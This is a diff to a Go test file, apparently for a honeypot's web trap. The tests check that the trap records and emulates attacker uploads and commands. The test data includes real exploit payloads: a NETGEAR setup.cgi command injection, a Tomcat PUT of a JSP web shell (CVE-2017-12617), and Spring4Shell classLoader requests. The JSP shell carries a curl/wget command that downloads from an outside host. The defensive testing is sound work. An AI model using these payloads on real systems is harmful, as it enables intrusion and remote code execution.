@@ -1,11 +1,16 @@
 package webtrap
 
 import (
+	"bytes"
+	"io"
 	"net/http"
 	"net/http/httptest"
+	"net/url"
 	"slices"
 	"strings"
 	"testing"
+
+	"github.com/tstromberg/confuSSHion/pkg/store"
 )
 
 func TestInjectedCommands(t *testing.T) {
@@ -101,5 +106,128 @@ func TestUnroutedInjectionRecorded(t *testing.T) {
 	}
 	if !sessionAs(t, st, "https/unrouted-injection", "root") {
 		t.Error("no unrouted-injection session")
+	}
+}
+
+// commandsRun returns the commands st's sessions of method ran, and their
+// output.
+func commandsRun(t *testing.T, st *store.Store, method string) map[string]string {
+	t.Helper()
+	sessions, err := st.ListSessions(t.Context(), 100)
+	if err != nil {
+		t.Fatalf("ListSessions: %v", err)
+	}
+	ran := map[string]string{}
+	for _, s := range sessions {
+		if s.AuthMethod != method {
+			continue
+		}
+		events, err := st.ListEvents(t.Context(), s.SID)
+		if err != nil {
+			t.Fatalf("ListEvents: %v", err)
+		}
+		for _, e := range events {
+			if e.Kind == "cmd" {
+				ran[e.Input] = e.Output
+			}
+		}
+	}
+	return ran
+}
+
+// TestUnroutedInjectionStartsInTmp checks that an unrouted command starts
+// where embedded CGIs run, so Mozi's "wget -O /tmp/netgear; sh netgear"
+// finds what it fetched.
+func TestUnroutedInjectionStartsInTmp(t *testing.T) {
+	srv, st := newUbuntuServer(t, 443)
+	req := httptest.NewRequest(http.MethodGet, "/setup.cgi?todo=syscmd&cmd=echo+x>netgear;chmod+755+netgear;pwd;ls+netgear", http.NoBody)
+	req.RemoteAddr = "198.51.100.31:40000"
+	srv.ServeHTTP(httptest.NewRecorder(), req)
+	ran := commandsRun(t, st, "https/unrouted-injection")
+	if out := ran["echo x>netgear;chmod 755 netgear;pwd;ls netgear"]; out != "/tmp\nnetgear\n" {
+		t.Errorf("ran %q", ran)
+	}
+}
+
+func TestShellPath(t *testing.T) {
+	tests := []struct {
+		method, target, body, want string
+	}{
+		{http.MethodPut, "/shell_1.jsp", "", "/shell_1.jsp"},
+		{http.MethodPut, "/shell_1.jsp/", "", "/shell_1.jsp"}, // CVE-2017-12617
+		{http.MethodPut, "/s1.ASPX", "", "/s1.ASPX"},
+		{http.MethodPut, "/SDK/webLanguage", "", ""},
+		{http.MethodPost, "/", "class.module.classLoader.resources.context.parent.pipeline[1].name=dirContext&" +
+			"class.module.classLoader.resources.context.parent.pipeline[1].test.name=foo", "/foo.jsp"},
+		{http.MethodPost, "/", "class.module.classLoader.resources.context.parent.pipeline.first.suffix=.jsp&" +
+			"class.module.classLoader.resources.context.parent.pipeline.first.prefix=tomcatwar", "/tomcatwar.jsp"},
+		{http.MethodPost, "/login", "user=a&pass=b", ""},
+	}
+	for _, tt := range tests {
+		r := httptest.NewRequest(tt.method, tt.target, strings.NewReader(tt.body))
+		if got, _ := shellPath(r, []byte(tt.body)); got != tt.want {
+			t.Errorf("shellPath(%s %s) = %q, want %q", tt.method, tt.target, got, tt.want)
+		}
+	}
+}
+
+// TestWebShellRunsWhenRequested follows the uploads seen on 2026-12-07: a
+// Tomcat PUT of a JSP shell and a Spring4Shell dirContext filter. Each
+// shell's command runs when its uploader requests it, and not before, nor
+// for anyone else.
+func TestWebShellRunsWhenRequested(t *testing.T) {
+	const cmd = "(curl -sL https://198.51.100.7/d -o /tmp/d.tgz || wget -q -O /tmp/d.tgz https://198.51.100.7/d) >/dev/null 2>&1"
+	jsp := `<% Runtime.getRuntime().exec(new String[]{"sh","-c","` + cmd + `"}); out.println("c_1"); %>`
+	tests := []struct {
+		name    string
+		upload  *http.Request
+		request string
+	}{
+		{"tomcat PUT", httptest.NewRequest(http.MethodPut, "/shell_1.jsp/", strings.NewReader(jsp)), "/shell_1.jsp"},
+		{"spring4shell", httptest.NewRequest(http.MethodPost, "/", strings.NewReader(
+			"class.module.classLoader.resources.context.parent.pipeline[1].name=dirContext&"+
+				"class.module.classLoader.resources.context.parent.pipeline[1].test.name=foo&"+
+				"class.module.classLoader.resources.context.parent.pipeline[1].test.testClass="+url.QueryEscape(jsp))), "/foo.jsp"},
+	}
+	for _, tt := range tests {
+		t.Run(tt.name, func(t *testing.T) {
+			srv, st := newUbuntuServer(t, 443) // Metabase
+			body, err := io.ReadAll(tt.upload.Body)
+			if err != nil {
+				t.Fatal(err)
+			}
+			tt.upload.Body = io.NopCloser(bytes.NewReader(body))
+			if tt.upload.Method == http.MethodPost {
+				tt.upload.Header.Set("Content-Type", "application/x-www-form-urlencoded")
+			}
+			tt.upload.RemoteAddr = "198.51.100.32:40000"
+			srv.ServeHTTP(httptest.NewRecorder(), tt.upload)
+			if !sessionAs(t, st, "https/webshell-upload", "www-data") {
+				t.Error("upload not recorded")
+			}
+			if ran := commandsRun(t, st, "https/unrouted-injection"); len(ran) != 0 {
+				t.Errorf("upload ran %q", ran)
+			}
+
+			other := httptest.NewRequest(http.MethodGet, tt.request, http.NoBody)
+			other.RemoteAddr = "203.0.113.9:40000"
+			srv.ServeHTTP(httptest.NewRecorder(), other)
+			if ran := commandsRun(t, st, "https/webshell-exec"); len(ran) != 0 {
+				t.Errorf("another client's request ran %q", ran)
+			}
+
+			get := httptest.NewRequest(http.MethodGet, tt.request, http.NoBody)
+			get.RemoteAddr = "198.51.100.32:40001"
+			rec := httptest.NewRecorder()
+			srv.ServeHTTP(rec, get)
+			if !strings.Contains(rec.Body.String(), "<title>Metabase</title>") {
+				t.Errorf("GET %s = %d %.100q, want Metabase's answer", tt.request, rec.Code, rec.Body.String())
+			}
+			if ran := commandsRun(t, st, "https/webshell-exec"); len(ran) != 1 {
+				t.Errorf("GET ran %q, want %q", ran, cmd)
+			} else if _, ok := ran[cmd]; !ok {
+				t.Errorf("GET ran %q, want %q", ran, cmd)
+			}
+		})
 	}
 }
